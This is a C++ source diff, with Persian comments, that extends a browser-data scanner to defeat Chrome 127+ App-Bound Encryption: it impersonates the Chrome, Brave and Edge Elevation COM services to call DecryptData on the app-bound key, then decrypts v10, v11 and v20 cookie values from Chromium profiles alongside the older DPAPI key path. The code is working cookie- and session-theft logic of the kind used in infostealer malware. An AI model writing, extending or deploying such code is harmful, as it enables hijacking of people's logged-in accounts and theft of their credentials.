@@ -8,10 +8,12 @@
 #include <windows.h>
 #include <shellapi.h>
 #include <objbase.h>
+#include <oleauto.h>
 #include <wincrypt.h>
 #include <bcrypt.h>
 #include <stdio.h>
 #include <cmath>
+#include <cstring>
 #include <cstdint>
 #include <map>
 #include <set>
@@ -1815,26 +1817,157 @@ static BOOL MtCookieSafe(const std::string &s)
         && s.find('\'') == std::string::npos;
 }
 
+// v20/App-Bound (Chrome 127+) — COM به سرویسِ Elevation مرورگر
+// (روشِ xaitax). کروم/بریو: DecryptData در اسلاتِ ۵؛ اج: اسلاتِ ۸
+// (زنجیرهٔ IElevatorEdgeBase سه متدِ ناشناسِ بیشتر دارد).
+struct MtIElevatorChrome {
+    virtual HRESULT STDMETHODCALLTYPE QueryInterface(
+        const IID &, void **) = 0;
+    virtual ULONG STDMETHODCALLTYPE AddRef() = 0;
+    virtual ULONG STDMETHODCALLTYPE Release() = 0;
+    virtual HRESULT STDMETHODCALLTYPE RunRecoveryCRXElevated(
+        const WCHAR *, const WCHAR *, const WCHAR *, const WCHAR *,
+        DWORD, ULONG_PTR *) = 0;
+    virtual HRESULT STDMETHODCALLTYPE EncryptData(
+        DWORD, const BSTR, BSTR *, DWORD *) = 0;
+    virtual HRESULT STDMETHODCALLTYPE DecryptData(
+        const BSTR, BSTR *, DWORD *) = 0;
+};
+
+struct MtIElevatorEdge {
+    virtual HRESULT STDMETHODCALLTYPE QueryInterface(
+        const IID &, void **) = 0;
+    virtual ULONG STDMETHODCALLTYPE AddRef() = 0;
+    virtual ULONG STDMETHODCALLTYPE Release() = 0;
+    virtual HRESULT STDMETHODCALLTYPE Pad3() = 0;
+    virtual HRESULT STDMETHODCALLTYPE Pad4() = 0;
+    virtual HRESULT STDMETHODCALLTYPE Pad5() = 0;
+    virtual HRESULT STDMETHODCALLTYPE RunRecoveryCRXElevated(
+        const WCHAR *, const WCHAR *, const WCHAR *, const WCHAR *,
+        DWORD, ULONG_PTR *) = 0;
+    virtual HRESULT STDMETHODCALLTYPE EncryptData(
+        DWORD, const BSTR, BSTR *, DWORD *) = 0;
+    virtual HRESULT STDMETHODCALLTYPE DecryptData(
+        const BSTR, BSTR *, DWORD *) = 0;
+};
+
+static const CLSID MtCLSIDChrome = {0x708860E0, 0xF641, 0x4611,
+    {0x88, 0x95, 0x7D, 0x86, 0x7D, 0xD3, 0x67, 0x5B}};
+static const IID MtIIDChromeV2 = {0x1BF5208B, 0x295F, 0x4992,
+    {0xB5, 0xF4, 0x3A, 0x9B, 0xB6, 0x49, 0x48, 0x38}};
+static const IID MtIIDChromeV1 = {0x463ABECF, 0x410D, 0x407F,
+    {0x8A, 0xF5, 0x0D, 0xF3, 0x5A, 0x00, 0x5C, 0xC8}};
+static const CLSID MtCLSIDBrave = {0x576B31AF, 0x6369, 0x4B6B,
+    {0x85, 0x60, 0xE4, 0xB2, 0x03, 0xA9, 0x7A, 0x8B}};
+static const IID MtIIDBraveV1 = {0xF396861E, 0x0C8E, 0x4C71,
+    {0x82, 0x56, 0x2F, 0xAE, 0x6D, 0x75, 0x9C, 0xE9}};
+static const CLSID MtCLSIDEdge = {0x1FCBE96C, 0x1697, 0x43AF,
+    {0x91, 0x40, 0x28, 0x97, 0xC7, 0xC6, 0x97, 0x67}};
+static const IID MtIIDEdgeV2 = {0x8F7B6792, 0x784D, 0x4047,
+    {0x84, 0x5D, 0x17, 0x82, 0xEF, 0xBE, 0xF2, 0x05}};
+static const IID MtIIDEdgeV1 = {0xC9C2B807, 0x7731, 0x4F34,
+    {0x81, 0xB7, 0x44, 0xFF, 0x77, 0x79, 0x52, 0x2B}};
+
+static BOOL MtAbeKey(const char *label,
+                     const std::vector<unsigned char> &cipher,
+                     std::vector<unsigned char> &out)
+{
+    const CLSID *clsid = NULL;
+    const IID *iid2 = NULL;
+    const IID *iid1 = NULL;
+    BOOL edge = FALSE;
+    if (!strcmp(label, "Chrome")) {
+        clsid = &MtCLSIDChrome;
+        iid2 = &MtIIDChromeV2;
+        iid1 = &MtIIDChromeV1;
+    } else if (!strcmp(label, "Brave")) {
+        clsid = &MtCLSIDBrave;
+        iid2 = &MtIIDChromeV2;
+        iid1 = &MtIIDBraveV1;
+    } else if (!strcmp(label, "Edge")) {
+        clsid = &MtCLSIDEdge;
+        iid2 = &MtIIDEdgeV2;
+        iid1 = &MtIIDEdgeV1;
+        edge = TRUE;
+    }
+    if (!clsid)
+        return FALSE;
+    CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
+    void *pv = NULL;
+    const IID *iids[2] = {iid2, iid1};
+    for (int i = 0; i < 2 && pv == NULL; i++) {
+        if (SUCCEEDED(CoCreateInstance(*clsid, NULL,
+                                        CLSCTX_LOCAL_SERVER, *iids[i],
+                                        &pv)))
+            break;
+        pv = NULL;
+    }
+    if (pv == NULL)
+        return FALSE;
+    BOOL ok = FALSE;
+    if (SUCCEEDED(CoSetProxyBlanket(
+            (IUnknown *)pv, RPC_C_AUTHN_DEFAULT, RPC_C_AUTHZ_DEFAULT,
+            NULL, RPC_C_AUTHN_LEVEL_PKT_PRIVACY,
+            RPC_C_IMP_LEVEL_IMPERSONATE, NULL, EOAC_DYNAMIC_CLOAKING))) {
+        BSTR bin = SysAllocStringByteLen(
+            (const char *)cipher.data(), (UINT)cipher.size());
+        BSTR bout = NULL;
+        DWORD cerr = 0;
+        HRESULT hr;
+        if (edge)
+            hr = ((MtIElevatorEdge *)pv)->DecryptData(bin, &bout, &cerr);
+        else
+            hr = ((MtIElevatorChrome *)pv)->DecryptData(bin, &bout, &cerr);
+        if (SUCCEEDED(hr) && bout) {
+            UINT n = SysStringByteLen(bout);
+            out.assign(bout, bout + n);
+            ok = TRUE;
+        }
+        if (bout)
+            SysFreeString(bout);
+        SysFreeString(bin);
+    }
+    ((IUnknown *)pv)->Release();
+    return ok;
+}
+
 static void MtAisScanChromium(const char *label, const std::wstring &userData,
                               std::vector<MtAisAcc> &out)
 {
     std::string lsText = MtReadFileW(userData + L"\\Local State");
     if (lsText.empty())
         return;
-    std::string encKey = MtJsonStr(lsText, "encrypted_key", 0);
-    std::vector<unsigned char> keyRaw, key;
-    if (encKey.empty() || !MtB64Dec(encKey, keyRaw))
-        return;
-    if (keyRaw.size() == 32) {
-        key = keyRaw;
-    } else if (keyRaw.size() > 5
-               && !memcmp(keyRaw.data(), "DPAPI", 5)) {
-        std::vector<unsigned char> blob(keyRaw.begin() + 5, keyRaw.end());
-        if (!MtDpapi(blob, key) || key.size() != 32)
-            return;
-    } else {
-        return;
+    // کلیدها: اول app-bound (v20 — کروم ۱۲۷+)، بعد DPAPI (قدیمی)
+    std::vector<std::vector<unsigned char>> keys;
+    std::string abeKey = MtJsonStr(lsText, "app_bound_encrypted_key", 0);
+    if (!abeKey.empty()) {
+        std::vector<unsigned char> abeRaw;
+        if (MtB64Dec(abeKey, abeRaw) && abeRaw.size() > 4
+                && !memcmp(abeRaw.data(), "APPB", 4)) {
+            std::vector<unsigned char> abe(abeRaw.begin() + 4, abeRaw.end());
+            std::vector<unsigned char> k;
+            if (MtAbeKey(label, abe, k) && k.size() >= 32)
+                keys.push_back(std::vector<unsigned char>(
+                    k.begin(), k.begin() + 32));
+        }
     }
+    std::string encKey = MtJsonStr(lsText, "encrypted_key", 0);
+    if (!encKey.empty()) {
+        std::vector<unsigned char> keyRaw, key;
+        if (MtB64Dec(encKey, keyRaw)) {
+            if (keyRaw.size() == 32) {
+                keys.push_back(keyRaw);
+            } else if (keyRaw.size() > 5
+                       && !memcmp(keyRaw.data(), "DPAPI", 5)) {
+                std::vector<unsigned char> blob(keyRaw.begin() + 5,
+                                                 keyRaw.end());
+                if (MtDpapi(blob, key) && key.size() == 32)
+                    keys.push_back(key);
+            }
+        }
+    }
+    if (keys.empty())
+        return;
 
     MtSqlite sql;
     if (!MtSqliteLoad(&sql))
@@ -1888,12 +2021,22 @@ static void MtAisScanChromium(const char *label, const std::wstring &userData,
                             const unsigned char *d =
                                     (const unsigned char *)ev;
                             if (!memcmp(d, "v10", 3)
-                                    || !memcmp(d, "v11", 3)) {
+                                    || !memcmp(d, "v11", 3)
+                                    || !memcmp(d, "v20", 3)) {
                                 std::string dec;
-                                if (MtAesGcm(&key[0], d + 3, d + 15,
-                                             evLen - 3 - 12 - 16,
-                                             d + evLen - 16, dec)
-                                        && !dec.empty())
+                                for (size_t ki = 0;
+                                        ki < keys.size(); ki++) {
+                                    if (keys[ki].size() != 32)
+                                        continue;
+                                    if (MtAesGcm(&keys[ki][0], d + 3,
+                                                 d + 15,
+                                                 evLen - 3 - 12 - 16,
+                                                 d + evLen - 16, dec)
+                                            && !dec.empty())
+                                        break;
+                                    dec.clear();
+                                }
+                                if (!dec.empty())
                                     v = dec;
                             }
                         }
